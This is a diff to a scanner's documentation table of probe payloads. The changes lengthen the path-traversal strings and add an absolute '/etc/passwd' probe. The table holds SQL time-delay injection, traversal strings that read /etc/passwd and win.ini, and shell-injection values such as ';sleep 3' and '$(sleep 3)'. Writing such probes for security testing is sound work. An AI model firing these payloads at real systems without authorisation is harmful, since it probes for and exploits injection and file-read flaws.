@@ -124,10 +124,11 @@ length is the original URL length plus the encoded payload.
 | A2.2 | time | `'; WAITFOR DELAY '0:0:3'-- -` | SQL Server delay (stacked statement) | Intrusive (executes a second statement) |
 | A2.3 | absolute | `https://sgk-probe.invalid` | Server-side redirect to a foreign host | Harmless |
 | A2.3 | protocol-relative | `//sgk-probe.invalid` | Same, filter variant | Harmless |
-| A2.4 | linux | `../../../../etc/passwd` | Relative traversal | Intrusive (reads a file on vulnerable hosts) |
+| A2.4 | linux | `../../../../../../../../etc/passwd` (depth 8, v2) | Relative traversal | Intrusive (reads a file on vulnerable hosts) |
 | A2.4 | linux_encoded | `%2e%2e%2f…etc%2fpasswd` (double-encoded on the wire) | Double-decoding traversal | Intrusive |
-| A2.4 | windows | `..\..\..\..\windows\win.ini` | Backslash traversal | Intrusive |
-| A2.4 | nested_bypass | `....//....//....//....//etc/passwd` | Bypass single-pass `../` stripping | Intrusive |
+| A2.4 | windows | `..\..\..\..\..\..\..\..\windows\win.ini` (depth 8) | Backslash traversal | Intrusive |
+| A2.4 | nested_bypass | `....//....//....//....//....//....//....//....//etc/passwd` (depth 8) | Bypass single-pass `../` stripping | Intrusive |
+| A2.4 | linux_absolute | `/etc/passwd` (v2) | Absolute path, for applications that open the value as given | Intrusive (reads a file on vulnerable hosts) |
 | A2.5 | semicolon | `;sleep 3` | Shell separator | **Intrusive (executes `sleep` on vulnerable hosts)** |
 | A2.5 | pipe | `\|sleep 3` | Pipe | Intrusive |
 | A2.5 | subshell | `$(sleep 3)` | Command substitution | Intrusive |
